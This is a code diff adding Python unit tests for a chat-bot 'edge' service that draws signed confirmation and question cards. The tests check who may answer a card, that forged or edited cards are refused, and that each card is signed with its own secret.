+        text = self.serve(e, kw.get("rid", "RQ"), kw.get("by", "BA"), kw.get("channel", "C"))
+        self.assertTrue(text.startswith("card "), text)
+        return self.mm.posts[text.split()[1]]
+
+    @staticmethod
+    def buttons(post):
+        return {a["name"]: a["integration"]["context"] for att in post["props"]["attachments"]
+                for a in att.get("actions") or []}
+
+    def records(self):
+        return [p["props"][attest.PRESS] for p in self.mm.posts.values() if (p.get("props") or {}).get(attest.PRESS)]
+
+    def hit(self, e, post, name, user="UA"):
+        return e.handle_action({"user_id": user, "post_id": post["id"], "trigger_id": "TRG",
+                                "context": self.buttons(post)[name]})
+
+    def test_confirm_only_by_allowed(self):
+        e = self.edge()
+        card = self.card(e, self.confirm_payload())
+        r = self.hit(e, card, "✅ Confirm", user="UH")[1]
+        self.assertIn("Confirmed by @alice or @bob", r["ephemeral_text"])
+        self.assertEqual(self.records(), [])
+        self.hit(e, card, "✅ Confirm", user="UB")
+        got = self.mm.posts[card["id"]]
+        self.assertEqual(got["props"]["aimost_confirm"]["by"], "bob")
+        self.assertIn("✅ confirmed — @bob", got["message"])
+        self.assertTrue(got["message"].endswith("✅ confirmed — @bob"), "the text the presser saw stays, with the outcome")
+        self.assertEqual((got["props"]["attachments"], got["props"]["agent"]), ([], "deployer"))
+
+    def test_a_second_press_on_an_answered_confirmation_is_not_recorded(self):
+        e = self.edge()
+        card = self.card(e, self.confirm_payload())
+        ctx = dict(self.buttons(card)["❌ Cancel"])
+        self.hit(e, card, "✅ Confirm", user="UA")
+        code, r = e.handle_action({"user_id": "UB", "post_id": card["id"], "trigger_id": "T", "context": ctx})
+        self.assertIn("already been answered", r["ephemeral_text"])
+        self.assertEqual(len(self.records()), 1)
+
+    def test_a_bot_request_becomes_an_edge_card(self):
+        e = self.edge()
+        card = self.card(e, self.confirm_payload())
+        self.assertEqual((card["user_id"], card["channel_id"]), ("uEDGE", "C"))
+        self.assertEqual(sorted(self.buttons(card)), ["✅ Confirm", "❌ Cancel"])
+        meta = card["props"]["aimost_card"]
+        self.assertEqual((meta["kind"], meta["id"], meta["requester"], meta["request"]), ("confirm", "c1c1c1c1", "BA", "RQ"))
+        self.assertIn("@alice-deployer", card["message"].splitlines()[0], "the first line names the bot that asks")
+        self.assertIn("ansible-playbook deploy.yml", card["message"])
+
+    def test_the_card_is_drawn_in_the_requests_thread(self):
+        e = self.edge()
+        card = self.card(e, self.confirm_payload(), root="ROOT")
+        self.assertEqual(card["root_id"], "ROOT")
+
+    def test_a_request_of_another_author_is_refused(self):
+        e = self.edge()
+        self.request(self.confirm_payload())                                  # written by BA
+        self.refused(self.serve(e, user="BB"))                                # called by BB
+        self.assertEqual(self.mm.requests("POST", r"^/posts$"), [], "no card")
+
+    def test_a_request_is_served_once_and_fresh(self):
+        e = self.edge()
+        self.request(self.confirm_payload())
+        self.assertTrue(self.serve(e).startswith("card "))
+        self.refused(self.serve(e))
+        self.request(self.confirm_payload(), rid="OLD", age_ms=120_000)
+        self.refused(self.serve(e, "OLD"))
+        self.assertEqual(len(self.mm.requests("POST", r"^/posts$")), 1, "one card, not three")
+
+    def test_a_request_from_another_channel_or_a_person_is_refused(self):
+        e = self.edge()
+        self.request(self.confirm_payload())
+        self.refused(self.serve(e, channel="OTHER"))
+        self.mm.post("RP", "UH", {"aimost_card_request": self.confirm_payload()}, create_at=int(time.time() * 1000))
+        self.assertIn("not open to you", self.serve(e, "RP", user="UH"))      # a person: the registry says so, no card
+        self.assertEqual(self.mm.requests("POST", r"^/posts$"), [])
+
+    def test_a_request_that_fails_the_checks_is_refused(self):
+        e = self.edge()
+        bad = dict(CONFIRM_SPEC)
+        del bad["do"]
+        self.request(self.confirm_payload(spec=bad), rid="R1")
+        self.refused(self.serve(e, "R1"))
+        self.request(self.confirm_payload(to=["alice-deployer"]), rid="R2")
+        self.refused(self.serve(e, "R2"))
+        spec = json.loads(json.dumps(ASK_SPEC))
+        spec["parts"][0]["options"] = ["x" * 41, "no"]
+        self.request(self.ask_payload(spec=spec), rid="R3")
+        self.refused(self.serve(e, "R3"))
+        self.assertEqual(self.mm.requests("POST", r"^/posts$"), [])
+
+    def test_cancel_is_no(self):
+        e = self.edge()
+        card = self.card(e, self.confirm_payload())
+        code, _ = self.hit(e, card, "❌ Cancel")
+        self.assertEqual(code, 200)
+        (rec,) = self.records()
+        self.assertEqual((rec["kind"], rec["answer"], rec["id"], rec["user_id"], rec["requester"], rec["author"]),
+                         ("confirm", "no", "c1c1c1c1", "UA", "BA", "uEDGE"))
+
+    def test_confirm_is_yes_and_the_card_is_closed_through_the_posts_api(self):
+        e = self.edge()
+        card = self.card(e, self.confirm_payload())
+        self.hit(e, card, "✅ Confirm", user="UB")
+        (rec,) = self.records()
+        self.assertEqual((rec["answer"], rec["user_id"]), ("yes", "UB"))
+        self.assertTrue(self.mm.requests("PUT", r"/posts/%s/patch" % card["id"]), "the edge edits its card itself")
+        self.assertIn("✅ confirmed — @bob", self.mm.posts[card["id"]]["message"])
+        self.assertEqual(self.mm.posts[card["id"]]["props"]["attachments"], [])
+        self.assertEqual(self.mm.posts[card["id"]]["props"]["aimost_card"]["requester"], "BA", "the card keeps its meta")
+
+    def test_a_press_on_a_bot_drawn_card_is_not_recorded(self):
+        e = self.edge(EDGE_SECRET="s3")
+        msg, atts = confirm.render_confirm_spec("c9c9c9c9", dict(CONFIRM_SPEC), [], "deployer", "edge:1", {"secret": "s3"})
+        self.mm.post("DRAWN", "BA", {"attachments": atts, "agent": "deployer"}, msg)
+        ctx = atts[0]["actions"][0]["integration"]["context"]
+        code, r = e.handle_action({"user_id": "UA", "post_id": "DRAWN", "trigger_id": "T", "context": ctx})
+        self.assertEqual(code, 200)
+        self.assertIn("not drawn by the edge", r["ephemeral_text"])
+        self.assertEqual(self.records(), [])
+
+    def test_a_forged_button_context_is_refused(self):
+        e = self.edge()
+        card = self.card(e, self.confirm_payload())
+        ctx = dict(self.buttons(card)["❌ Cancel"], answer="yes")           # a context changed on its way
+        code, r = e.handle_action({"user_id": "UA", "post_id": card["id"], "trigger_id": "T", "context": ctx})
+        self.assertEqual(self.records(), [])
+        self.assertNotEqual(r, {})
+
+    def test_a_card_edited_by_another_is_not_pressed(self):
+        e = self.edge()
+        card = self.card(e, self.confirm_payload())
+        self.mm.posts[card["id"]]["edit_at"] = 999999            # someone edited it after the edge's last write
+        self.hit(e, card, "✅ Confirm")
+        self.assertEqual(self.records(), [])
+
+    def test_close_and_redraw_act_only_on_the_edges_own_card_of_that_requester(self):
+        e = self.edge()
+        card = self.card(e, self.confirm_payload())
+        self.request({"kind": "close", "card": card["id"], "outcome": "expired", "why": ""}, rid="R2", by="BB")
+        self.refused(self.serve(e, "R2", user="BB"))
+        self.mm.post("DRAWN", "BA", {"agent": "deployer"}, "🛡 a card a bot drew")
+        self.request({"kind": "close", "card": "DRAWN", "outcome": "expired", "why": ""}, rid="R3")
+        self.refused(self.serve(e, "R3"))
+        self.assertEqual(self.mm.posts["DRAWN"]["message"], "🛡 a card a bot drew")
+        self.request({"kind": "close", "card": card["id"], "outcome": "expired", "why": ""}, rid="R4")
+        self.assertEqual(self.serve(e, "R4"), "card " + card["id"])
+        self.assertIn("expired", self.mm.posts[card["id"]]["message"])
+        self.assertEqual(self.mm.posts[card["id"]]["props"]["attachments"], [])
+        self.request({"kind": "redraw", "card": card["id"]}, rid="R5", by="BB")
+        self.refused(self.serve(e, "R5", user="BB"))
+
+    def test_a_question_card_is_closed_as_cancelled(self):
+        e = self.edge()
+        card = self.card(e, self.ask_payload())
+        self.request({"kind": "close", "card": card["id"], "outcome": "cancelled", "why": "moot"}, rid="R2")
+        self.assertEqual(self.serve(e, "R2"), "card " + card["id"])
+        got = self.mm.posts[card["id"]]
+        self.assertTrue(got["message"].startswith("⏹ Question cancelled: moot"), got["message"])
+        self.assertEqual(got["props"]["aimost_cancelled"]["why"], "moot")
+
+    def test_two_parts_are_redrawn_by_the_edge(self):
+        e = self.edge()
+        spec = json.loads(json.dumps(SPEC2))
+        spec["to"] = ["alice"]
+        card = self.card(e, self.ask_payload(spec=spec, to=["alice"]))
+        ctx = [a["integration"]["context"] for att in card["props"]["attachments"] for a in att.get("actions") or []
+               if a["integration"]["context"].get("part") == 1 and a["integration"]["context"].get("option") == 2][0]
+        code, r = e.handle_action({"user_id": "UA", "post_id": card["id"], "trigger_id": "T", "context": ctx})
+        self.assertEqual(code, 200)
+        got = self.mm.posts[card["id"]]
+        self.assertIn("Answered 1 of 2", got["message"])
+        self.assertEqual(got["props"]["aimost_answers"]["1"]["option"], 2)
+        self.assertEqual(got["props"]["aimost_card"]["requester"], "BA", "a redraw keeps who asked")
+        part2 = [a for att in got["props"]["attachments"] for a in att.get("actions") or []
+                 if a["integration"]["context"].get("part") == 2]
+        self.assertTrue(part2, "the second part still has its buttons")
+        self.assertTrue(self.mm.requests("PUT", r"/posts/%s/patch" % card["id"]), "written by the edge through the posts API")
+        ctx2 = part2[0]["integration"]["context"]
+        code, r = e.handle_action({"user_id": "UA", "post_id": card["id"], "trigger_id": "T", "context": ctx2})
+        self.assertEqual(self.mm.posts[card["id"]]["props"]["aimost_answers"]["2"]["option"], ctx2["option"],
+                         "the edge's own last write does not stop the next press")
+        self.assertEqual(len(self.records()), 2)
+
+    def sink_spec(self, url, ctx=None):
+        spec = json.loads(json.dumps(SPEC2))
+        spec["to"] = ["alice"]
+        spec["parts"][0]["actions"] = [{"name": "No, stop", "type": "button",
+                                        "integration": {"url": url, "context": ctx or {"part": 2, "option": 1}}}]
+        return spec
+
+    def test_a_plugin_button_pointing_at_the_edge_is_refused(self):
+        e = self.edge()
+        for n, url in enumerate(("http://edge:1/action", "http://edge:1/action/", "http://EDGE:1/Action", "edge:1/action",
+                                 "http://edge:1/other", "HTTP://Edge:1")):
+            self.request(self.ask_payload(spec=self.sink_spec(url), to=["alice"]), rid=f"R{n}")
+            self.refused(self.serve(e, f"R{n}"), "edge")
+        self.assertEqual(self.mm.requests("POST", r"^/posts$"), [], "no card")
+
+    def test_no_plugin_button_carries_the_edges_signature(self):
+        e = self.edge()
+        card = self.card(e, self.ask_payload(spec=self.sink_spec("http://plugin:9/press"), to=["alice"]))
+        plugin = [a for att in card["props"]["attachments"] for a in att.get("actions") or []
+                  if a["integration"]["url"] == "http://plugin:9/press"]
+        self.assertEqual(len(plugin), 1)
+        self.assertEqual(plugin[0]["integration"]["context"], {"part": 2, "option": 1}, "left as the plugin gave it")
+        card = self.card(e, self.ask_payload(spec=self.sink_spec("http://plugin:9/press", {"csig": "x", "card": "y"}),
+                                             to=["alice"]), rid="R2")
+        ctx = [a for att in card["props"]["attachments"] for a in att.get("actions") or []
+               if a["integration"]["url"] == "http://plugin:9/press"][0]["integration"]["context"]
+        self.assertNotEqual(ctx.get("csig"), edgecards.sign(e, dict(ctx, card=card["props"]["aimost_card"]["nonce"])))
+
+    def test_close_and_redraw_need_a_card_nobody_edited(self):
+        e = self.edge()
+        card = self.card(e, self.ask_payload())
+        self.mm.posts[card["id"]]["edit_at"] = 999999
+        for n, body in enumerate(({"kind": "redraw"}, {"kind": "close", "outcome": "cancelled", "why": "x"})):
+            self.request(dict(body, card=card["id"]), rid=f"R{n}")
+            self.refused(self.serve(e, f"R{n}"), "edit")
+
+    def test_redraw_signs_only_what_the_edge_published(self):
+        e = self.edge()
+        card = self.card(e, self.ask_payload())
+        self.mm.posts[card["id"]]["props"]["aimost_ask"]["parts"][0]["options"] = ["go", "stop"]   # a changed spec
+        self.request({"kind": "redraw", "card": card["id"]}, rid="R2")
+        self.refused(self.serve(e, "R2"), "spec")
+
+    def test_redraw_after_decline_or_cancel_draws_no_buttons(self):
+        e = self.edge()
+        card = self.card(e, self.ask_payload())
+        self.hit(e, card, "🚫 Decline", user="UB")
+        self.request({"kind": "redraw", "card": card["id"]}, rid="R2")
+        self.refused(self.serve(e, "R2"), "closed")
+        self.assertEqual(self.buttons(self.mm.posts[card["id"]]), {})
+        card = self.card(e, self.ask_payload(), rid="R3")
+        self.request({"kind": "close", "card": card["id"], "outcome": "cancelled", "why": "moot"}, rid="R4")
+        self.serve(e, "R4")
+        self.request({"kind": "redraw", "card": card["id"]}, rid="R5")
+        self.refused(self.serve(e, "R5"), "closed")
+        self.assertEqual(self.buttons(self.mm.posts[card["id"]]), {})
+
+    def test_the_edge_without_a_card_key_does_not_start(self):
+        err = self.edge(EDGE_MASTER=None, EDGE_SECRET="s3").check()
+        self.assertIn("EDGE_CARD_SECRET", err or "")
+        self.assertIsNone(self.edge(EDGE_MASTER=None, EDGE_SECRET="s3", EDGE_CARD_SECRET="c4rd").check())
+        self.assertIsNone(self.edge(EDGE_SECRET="s3").check())
+        from aimost import install
+        text = (install.DATA / "config" / "edge.env.example").read_text()
+        self.assertIn("EDGE_CARD_SECRET", text)
+
+    def test_the_connection_template_does_not_say_edge_secret_signs_cards(self):
+        from aimost import install
+        text = (install.DATA / "config" / "connection.env.example").read_text()
+        self.assertNotIn("signs question and confirmation buttons", text)
+
+    def test_a_dialog_of_a_card_is_signed_with_the_card_key_not_edge_secret(self):
+        import hashlib
+        import hmac
+        e = self.edge(EDGE_MASTER=None, EDGE_SECRET="s3", EDGE_CARD_SECRET="c4rd")
+        st = {"post_id": "CA", "q": "ask-1"}
+        body = json.dumps(st, sort_keys=True, ensure_ascii=False)
+        by_secret = hmac.new(b"s3", ("dialog|" + body).encode(), hashlib.sha256).hexdigest()
+        self.assertNotEqual(e.state_sig(st), by_secret, "a session can read EDGE_SECRET")
+
+    def test_no_dead_constant(self):
+        self.assertFalse(hasattr(edgecards, "CARD_BUTTON_KINDS"))
+
+    # ── a sink's plugin writes a ``done`` mark into the card: an edit by another account, and a legitimate one
+    def two_part_card(self, e, rid="RQ"):
+        spec = json.loads(json.dumps(SPEC2))
+        spec["to"] = ["alice"]
+        return self.card(e, self.ask_payload(spec=spec, to=["alice"]), rid=rid)
+
+    def plugin_writes(self, card, marks, edit_at=555555):
+        post = self.mm.posts[card["id"]]
+        post["props"]["aimost_answers"] = marks
+        post["edit_at"] = edit_at
+
+    DONE = {"option": 1, "by": "alice", "user_id": "UA", "at": 1, "done": "tracker"}
+
+    def part_ctx(self, card, part, option=2):
+        return [a["integration"]["context"] for att in self.mm.posts[card["id"]]["props"]["attachments"]
+                for a in att.get("actions") or [] if a["integration"]["context"].get("part") == part
+                and a["integration"]["context"].get("option") == option][0]
+
+    def test_a_done_mark_of_a_plugin_does_not_stop_the_card(self):
+        e = self.edge()
+        card = self.two_part_card(e)
+        self.plugin_writes(card, {"1": dict(self.DONE)})
+        code, r = e.handle_action({"user_id": "UA", "post_id": card["id"], "trigger_id": "T", "context": self.part_ctx(card, 2)})
+        self.assertEqual(len(self.records()), 1, r)
+        self.assertEqual(self.mm.posts[card["id"]]["props"]["aimost_answers"]["1"]["done"], "tracker", "the mark stays")
+        self.request({"kind": "redraw", "card": card["id"]}, rid="R2")
+        self.assertEqual(self.serve(e, "R2"), "card " + card["id"])
+        card = self.two_part_card(e, rid="R3")
+        self.plugin_writes(card, {"1": dict(self.DONE)})
+        self.request({"kind": "close", "card": card["id"], "outcome": "cancelled", "why": "moot"}, rid="R4")
+        self.assertEqual(self.serve(e, "R4"), "card " + card["id"])
+        self.assertIn("⏹ Question cancelled", self.mm.posts[card["id"]]["message"])
+
+    def test_other_edits_of_a_card_stay_edits(self):
+        e = self.edge()
+        card = self.two_part_card(e)
+        cid = card["id"]
+        orig = json.loads(json.dumps(self.mm.posts[cid]))
+        edits = {
+            "message": lambda p: p.update(message=p["message"] + " (and more)"),
+            "attachments": lambda p: p["props"]["attachments"][0]["actions"][0].update(name="renamed"),
+            "spec": lambda p: p["props"]["aimost_ask"]["parts"][0].update(options=["go", "stop"]),
+            "a non-done answer": lambda p: p["props"].update(aimost_answers={"1": {"option": 1, "by": "alice"}}),
+            "a done mark removed with another added": lambda p: p["props"].update(aimost_answers={}),
+        }
+        for name, edit in edits.items():
+            with self.subTest(name):
+                self.mm.posts[cid] = json.loads(json.dumps(orig))
+                edit(self.mm.posts[cid])
+                self.mm.posts[cid]["edit_at"] = 777777
+                code, r = e.handle_action({"user_id": "UA", "post_id": cid, "trigger_id": "T",
+                                           "context": self.part_ctx(card, 2)})
+                self.assertIn("changed by someone other than the edge", r["ephemeral_text"])
+        self.assertEqual(self.records(), [])
+
+    def test_a_done_mark_may_not_rewrite_an_answer_the_edge_took(self):
+        e = self.edge()
+        card = self.two_part_card(e)
+        self.hit_part(e, card, 1, 2)                                    # the owner answered part 1 through the edge
+        self.assertEqual(len(self.records()), 1)
+        marks = json.loads(json.dumps(self.mm.posts[card["id"]]["props"]["aimost_answers"]))
+        marks["1"] = dict(self.DONE, option=1)                          # the plugin rewrites it to say something else
+        self.plugin_writes(card, marks)
+        code, r = e.handle_action({"user_id": "UA", "post_id": card["id"], "trigger_id": "T", "context": self.part_ctx(card, 2)})
+        self.assertIn("changed by someone other than the edge", r["ephemeral_text"])
+        self.assertEqual(len(self.records()), 1)
+
+    def test_a_done_mark_once_set_is_not_rewritten(self):
+        from aimost import edgecards
+        e = self.edge()
+        card = self.two_part_card(e)
+        ctx2 = self.part_ctx(card, 2)
+        marks = json.loads(json.dumps(self.mm.posts[card["id"]]["props"].get("aimost_answers") or {}))
+        marks["1"] = dict(self.DONE, option=1)
+        self.plugin_writes(card, marks)                                 # the plugin marks part 1 done
+        self.assertTrue(edgecards.unedited(e, self.mm.posts[card["id"]]))
+        marks = json.loads(json.dumps(marks))
+        marks["1"]["option"] = 2                                        # someone swaps the option of that done mark
+        self.plugin_writes(card, marks, edit_at=666666)
+        self.assertFalse(edgecards.unedited(e, self.mm.posts[card["id"]]))
+        code, r = e.handle_action({"user_id": "UA", "post_id": card["id"], "trigger_id": "T", "context": ctx2})
+        self.assertIn("changed by someone other than the edge", r["ephemeral_text"])
+        self.assertEqual(len(self.records()), 0)
+
+    def hit_part(self, e, card, part, option):
+        return e.handle_action({"user_id": "UA", "post_id": card["id"], "trigger_id": "T",
+                                "context": self.part_ctx(card, part, option)})
+
+    def test_the_record_cap_names_the_card_it_forgets(self):
+        from aimost import edgecards
+        e = self.edge()
+        self.card(e, self.confirm_payload())
+        first = next(iter(edgecards._load(e)["edits"]))
+        old, edgecards.EDITS_KEEP = edgecards.EDITS_KEEP, 1
+        try:
+            self.card(e, self.confirm_payload(id="d2d2d2d2"), rid="R2")
+        finally:
+            edgecards.EDITS_KEEP = old
+        self.assertTrue(any(first in ln and "edit" in ln for ln in self.lines), self.lines)
+
+    def test_a_question_card_has_decline_and_the_ask_button_follows_the_request(self):
+        e = self.edge()
+        card = self.card(e, self.ask_payload())
+        self.assertIn("🚫 Decline", self.buttons(card))
+        self.assertNotIn("❓", self.buttons(card))
+        card = self.card(e, self.ask_payload(ask_button=True), rid="R2")
+        self.assertIn("❓", self.buttons(card))
+        self.assertNotIn("🚫 Decline", self.buttons(self.card(e, self.confirm_payload(), rid="R3")),
+                         "a confirmation has Cancel, not Decline")
+        self.assertIn("❓", self.buttons(self.card(e, self.confirm_payload(ask_button=True), rid="R4")))
+
+    def test_decline_closes_the_card(self):
+        e = self.edge()
+        card = self.card(e, self.ask_payload())
+        code, _ = self.hit(e, card, "🚫 Decline", user="UB")                       # bob is the addressee
+        self.assertEqual(code, 200)
+        (rec,) = self.records()
+        self.assertEqual((rec["kind"], rec["user_id"], rec["declined"], rec["requester"]), ("answer", "UB", True, "BA"))
+        self.assertNotIn("option", rec)
+        got = self.mm.posts[card["id"]]
+        self.assertIn("🚫 declined — @bob", got["message"])
+        self.assertEqual([a for att in got["props"]["attachments"] for a in att.get("actions") or []], [])
+
+    def test_a_non_addressee_cannot_decline(self):
+        e = self.edge()
+        card = self.card(e, self.ask_payload())
+        r = self.hit(e, card, "🚫 Decline", user="UA")[1]                           # alice is not an addressee
+        self.assertIn("@bob", r["ephemeral_text"])
+        self.assertEqual(self.records(), [])
+        self.assertIn("🚫 Decline", self.buttons(self.mm.posts[card["id"]]), "the question stays open")
+
+    def test_the_question_button_records_a_question(self):
+        e = self.edge()
+        card = self.card(e, self.confirm_payload(ask_button=True))
+        self.hit(e, card, "❓")
+        dlg = self.mm.requests("POST", "/actions/dialogs/open")[-1][2]["dialog"]
+        name = dlg["elements"][0]["name"]
+        code, r = e.handle_dialog({"user_id": "UA", "state": dlg["state"], "submission": {name: " which hosts? "}})
+        self.assertEqual((code, r), (200, {}))
+        (rec,) = self.records()
+        self.assertEqual((rec["kind"], rec["text"], rec["user_id"], rec["requester"]), ("question", "which hosts?", "UA", "BA"))
+        got = self.mm.posts[card["id"]]
+        self.assertIn("✅ Confirm", self.buttons(got), "the card stays open")
+        self.assertNotIn("aimost_confirm", got["props"], "a question is not an answer")
 
 
 class Http(World):
@@ -501,7 +956,7 @@ class Reload(IsolatedTest):
             so.bind(("127.0.0.1", 0))
             port = so.getsockname()[1]
         log = open(self.tmp / "edge.log", "w")
-        env = dict(os.environ, PYTHONPATH=str(pkg), EDGE_BOT_TOKEN="t", EDGE_SECRET="s", EDGE_LISTEN=f"127.0.0.1:{port}",
+        env = dict(os.environ, PYTHONPATH=str(pkg), EDGE_BOT_TOKEN="t", EDGE_SECRET="s", EDGE_CARD_SECRET="c", EDGE_LISTEN=f"127.0.0.1:{port}",
                    EDGE_RELOAD_S="0.1", EDGE_UNFOLLOW_EVERY_S="0", PYTHONDONTWRITEBYTECODE="1")
         p = subprocess.Popen([sys.executable, "-m", "aimost", "edge", "serve"], env=env, stderr=log, cwd=str(self.tmp))
 
